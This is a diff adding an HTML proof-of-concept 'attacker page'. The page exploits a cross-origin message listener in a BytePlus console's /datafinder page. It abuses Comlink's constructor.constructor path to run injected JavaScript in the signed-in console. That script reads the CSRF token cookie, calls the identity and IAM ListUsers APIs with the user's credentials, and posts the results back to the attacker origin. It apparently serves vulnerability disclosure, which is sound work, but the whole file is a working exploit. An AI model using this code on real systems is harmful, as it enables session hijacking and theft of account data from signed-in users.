@@ -1,0 +1,67 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow">
+<title>Attacker page: DataFinder Comlink bridge</title>
+<script>
+var HOST = new URLSearchParams(location.search).get('host') === 'console-embedded.byteplus.com' ? 'console-embedded.byteplus.com' : 'console.byteplus.com';
+var ORIGIN = 'https://' + HOST;
+// Only /datafinder may load in a frame here, so the console can't send its own frame to the sign-in page.
+document.write('<meta http-equiv="Content-Security-Policy" content="frame-src ' + ORIGIN + '/datafinder">');
+</script></head>
+<body style="font-family:sans-serif;padding:1.5em">
+<h1>Attacker page (another origin)</h1>
+<p>Demonstrates: this page runs its own JavaScript in the BytePlus console through the Comlink <code>message</code> listener of /datafinder. The script makes two read-only API calls. Use your own test account. The answers are only shown below; nothing is stored or sent anywhere.</p>
+<button id="go" style="font-size:1.2em;padding:.6em 1.2em">Open</button>
+<pre id="log" style="white-space:pre-wrap;word-break:break-all;font-size:1.1em"></pre>
+<iframe id="f" style="width:600px;height:200px"></iframe>
+<script>
+// Runs in the signed-in console window
+function injected(attacker) {
+  alert(document.domain);
+  var csrf = (document.cookie.match(/(?:^|; )csrfToken=([^;]+)/) || [])[1];
+  function get(path) {
+    return fetch(path, { credentials: 'include', headers: { 'X-Csrf-Token': csrf } }).then(function (r) { return r.text(); });
+  }
+  Promise.all([
+    get('/signin/status/identity'),
+    get('/api/top/iam/ap-southeast-1/2018-01-01/ListUsers?Limit=1')
+  ]).then(function (a) {
+    window.opener.postMessage({ poc: 1, ranOn: location.href, csrfToken: csrf, identity: a[0], users: a[1] }, attacker);
+  });
+}
+// Runs in the framed /datafinder page. It finds the console window by its name and starts injected() there.
+function framed(code) {
+  var w = window.open('', 'bpconsole');
+  var t = setInterval(function () {
+    try { if (w.location.host !== location.host || w.document.readyState !== 'complete') return; } catch (e) { return; }
+    clearInterval(t);
+    w.setTimeout(code, 0);
+  }, 200);
+}
+var MAIN = '(' + injected + ')(' + JSON.stringify(location.origin) + ')';
+var CODE = '(' + framed + ')(' + JSON.stringify(MAIN) + ')';
+
+var log = document.getElementById('log'), f = document.getElementById('f'), port, timer;
+function say(s) { log.textContent += s + '\n'; }
+window.addEventListener('message', function (e) {
+  if (e.origin !== ORIGIN || !e.data) return;
+  if (e.source === f.contentWindow && e.data.id === 'x1' && e.data.name === 'proxy' && !port) {
+    clearInterval(timer);
+    port = e.data.value;
+    say(HOST + ' answered ' + location.origin + ' with a function made from the attacker\'s code');
+  } else if (e.data.poc) {
+    say('\nReceived from ' + e.origin + '\n\nranOn: ' + e.data.ranOn + '\n\ncsrfToken: ' + e.data.csrfToken +
+      '\n\n/signin/status/identity:\n' + e.data.identity + '\n\nListUsers:\n' + e.data.users);
+  }
+});
+f.src = ORIGIN + '/datafinder';
+timer = setInterval(function () {
+  f.contentWindow.postMessage({ id: 'x1', type: 'CONSTRUCT', path: ['constructor', 'constructor'], argumentList: [{ type: 'RAW', value: CODE }] }, '*');
+}, 50);
+document.getElementById('go').onclick = function () {
+  if (!port) return say('the frame has not answered yet, wait and click again');
+  window.open(ORIGIN + '/home', 'bpconsole');
+  port.postMessage({ id: 'x2', type: 'APPLY', path: [], argumentList: [] });
+  say('opened ' + ORIGIN + '/home');
+};
+</script>
+</body></html>
